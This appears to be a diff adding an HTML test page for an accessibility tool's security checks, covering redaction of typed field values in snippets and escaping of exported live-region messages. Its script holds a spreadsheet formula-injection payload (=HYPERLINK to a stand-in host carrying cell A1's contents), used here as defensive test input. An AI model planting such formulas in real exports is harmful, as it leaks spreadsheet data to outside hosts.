@@ -1,0 +1,58 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Test Page: Data the Tool Stores and Exports</title>
+  <style>
+    body { font-family: system-ui, sans-serif; max-width: 800px; margin: 2rem auto; padding: 0 1rem; line-height: 1.6; }
+    /* Small on purpose: the Target size checker reports each one, so its
+       snippet (the opening tag) is in the findings. A target with no other
+       target in its 24px circle is a warn (spacing exception), one with a
+       neighbor in it a fail. */
+    .tiny { width: 12px; height: 12px; padding: 0; border: 1px solid #555; }
+  </style>
+</head>
+<body>
+  <main>
+    <h1>Data the Tool Stores and Exports</h1>
+    <p>
+      This page is for the E2E <code>[security]</code> checks. It has no accessibility lesson of its own.
+      The tool keeps a snippet of each reported element in its run history and in the CSV export, and it
+      exports live-region messages. Both can hold data from the page.
+    </p>
+
+    <h2>Field values in snippets</h2>
+    <p>
+      A <code>value</code> attribute can hold what a user typed (React writes a controlled input's value to
+      it) or what a server filled in. The snippet must not show it. On a button, a checkbox or a radio
+      button it is the label or the option, and it stays.
+    </p>
+    <form onsubmit="return false">
+      <label for="sec-email">Email</label>
+      <input class="tiny" id="sec-email" type="text" value="jane.doe@example.com" data-expect="warn">
+      <label for="sec-password">Password</label>
+      <input class="tiny" id="sec-password" type="password" value="hunter2-secret" data-expect="warn">
+      <label for="sec-untyped">No type attribute</label>
+      <input class="tiny" id="sec-untyped" value="555-0100" data-expect="fail">
+      <input class="tiny" id="sec-radio" type="radio" name="plan" value="premium" data-expect="fail">
+      <label for="sec-radio">Premium</label>
+      <input class="tiny" id="sec-submit" type="submit" value="Send" data-expect="warn">
+    </form>
+
+    <h2>A live-region message that looks like a formula</h2>
+    <p>
+      A spreadsheet runs a cell that starts with <code>=</code> as a formula. The exported log must not start
+      a cell with it.
+    </p>
+    <button type="button" id="sec-announce">Announce</button>
+    <div id="sec-log" role="log" aria-live="polite"></div>
+  </main>
+
+  <script>
+    document.getElementById('sec-announce').addEventListener('click', () => {
+      document.getElementById('sec-log').textContent = '=HYPERLINK("http://example.invalid/?d="&A1,"Open report")';
+    });
+  </script>
+</body>
+</html>
